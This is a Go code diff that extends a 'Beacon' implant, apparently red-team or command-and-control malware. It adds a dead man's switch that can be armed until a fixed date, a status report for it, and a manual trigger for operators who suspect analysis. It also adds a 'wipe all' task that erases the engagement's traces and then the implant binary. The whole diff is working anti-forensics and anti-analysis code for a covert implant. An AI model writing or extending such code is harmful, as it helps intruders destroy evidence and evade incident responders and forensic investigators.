@@ -462,6 +462,35 @@ func (b *Beacon) taskWipeDeadman(args map[string]any) Outcome {
 	return b.attested(Outcome{Code: 0, Out: []byte(text), Extra: meta})
 }
 
+// taskWipeDeadmanStatus reports whether the switch is armed, when it
+// fires, and what armed it.
+func (b *Beacon) taskWipeDeadmanStatus(args map[string]any) Outcome {
+	armed, info := forensicDeadmanStatus()
+	extra := map[string]any{"deadman_armed": armed}
+	for k, v := range info {
+		extra[k] = v
+	}
+	return b.attested(Outcome{Code: 0, Out: []byte(""), Extra: extra})
+}
+
+// taskWipeDeadmanTrigger fires the switch by hand: the operator who
+// suspects the implant is under analysis can end it immediately.
+func (b *Beacon) taskWipeDeadmanTrigger(args map[string]any) Outcome {
+	if err := forensicDeadmanTrigger(); err != nil {
+		return Outcome{Code: 1, Err: err.Error()}
+	}
+	return b.attested(Outcome{Code: 0, Out: []byte("wipe.deadman: the switch fired by hand\n"), Extra: map[string]any{}})
+}
+
+// taskWipeAll removes every trace of the engagement and then the
+// implant itself: state, journal, catalogue, dead-man state, binary.
+func (b *Beacon) taskWipeAll(args map[string]any) Outcome {
+	if out := b.taskWipeRun(args); out.Code != 0 {
+		return out
+	}
+	return b.taskWipeSelf(args)
+}
+
 // taskWipeSurvey is the survey of the artefacts of the engagement.
 func (b *Beacon) taskWipeSurvey(args map[string]any) Outcome {
 	findings := forensicSurvey()
@@ -854,14 +883,16 @@ func forensicDeadmanState() (deadmanState, bool) {
 
 // forensicDeadmanArm arms the dead man's switch.
 //
-// The implant ends itself when the operator stops checking in: an
-// implant that outlives its engagement is an implant nobody is
-// watching.  Every check-in of the operator renews the window, so the
-// switch fires only when the team goes quiet.
+// The switch is armed for a window of minutes, or until a fixed date
+// given as a unix timestamp (seconds).  Exactly one of the two is used:
+// when both are present the fixed date wins.  The operator stops
+// checking in, the deadline passes, and the implant takes its traces
+// with it and leaves.  Every check-in renews the window.
 func forensicDeadmanArm(args map[string]any) (string, map[string]any, error) {
 	minutes := u64Or(args, "minutes", 0)
+	until := u64Or(args, "until", 0)
 	path := forensicDeadman()
-	if minutes == 0 {
+	if minutes == 0 && until == 0 {
 		if err := os.Remove(path); err != nil {
 			if os.IsNotExist(err) {
 				return "wipe.deadman: the dead man's switch was already disarmed\n",
@@ -872,18 +903,29 @@ func forensicDeadmanArm(args map[string]any) (string, map[string]any, error) {
 		return "wipe.deadman: the dead man's switch is disarmed\n",
 			map[string]any{"wipe_deadman": int64(0)}, nil
 	}
-	deadline := time.Now().UnixMilli() + int64(minutes)*60_000
+	var deadline int64
+	var window string
+	if until > 0 {
+		deadline = int64(until) * 1000
+		window = fmt.Sprintf("until %s", time.Unix(int64(until), 0).UTC().Format("2006-01-02T15:04:05Z"))
+	} else {
+		deadline = time.Now().UnixMilli() + int64(minutes)*60_000
+		window = fmt.Sprintf("for %d minutes", minutes)
+	}
 	if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
 		return "", nil, err
 	}
+	// the file keeps "deadline|minutes": minutes is 0 when armed by date,
+	// and the reader only ever consults the deadline
 	body := fmt.Sprintf("%d|%d", deadline, minutes)
 	if err := os.WriteFile(path, []byte(body), 0o600); err != nil {
 		return "", nil, err
 	}
-	return fmt.Sprintf("wipe.deadman: the implant ends itself if the operator does not check in for %d minutes\n", minutes),
+	return fmt.Sprintf("wipe.deadman: the implant ends itself %s\n", window),
 		map[string]any{
 			"wipe_deadman":          int64(minutes),
 			"wipe_deadman_deadline": deadline / 1000,
+			"wipe_deadman_until":    until,
 		}, nil
 }
 
@@ -908,6 +950,40 @@ func forensicDeadmanFired() bool {
 		return false
 	}
 	return time.Now().UnixMilli() >= state.deadline
+}
+
+// forensicDeadmanStatus reports the state of the switch: whether it is
+// armed, when it fires, and what armed it (a window of minutes or a
+// fixed date).
+func forensicDeadmanStatus() (bool, map[string]any) {
+	state, ok := forensicDeadmanState()
+	if !ok {
+		return false, map[string]any{"armed": false}
+	}
+	left := state.deadline - time.Now().UnixMilli()
+	if left < 0 {
+		left = 0
+	}
+	info := map[string]any{
+		"armed":             true,
+		"deadline":          state.deadline / 1000,
+		"deadline_ms":       state.deadline,
+		"left_ms":           left,
+		"left_minutes":      left / 60_000,
+		"armed_for_minutes": state.minutes,
+		"armed_until":       state.minutes == 0 && state.deadline > 0,
+	}
+	return true, info
+}
+
+// forensicDeadmanTrigger fires the switch by hand: an operator who
+// suspects the implant is under analysis can end it immediately.
+func forensicDeadmanTrigger() error {
+	deadline := time.Now().UnixMilli() - 1
+	if err := os.MkdirAll(filepath.Dir(forensicDeadman()), 0o700); err != nil {
+		return err
+	}
+	return os.WriteFile(forensicDeadman(), []byte(fmt.Sprintf("%d|0", deadline)), 0o600)
 }
 
 // ---------------------------------------------------------------------------
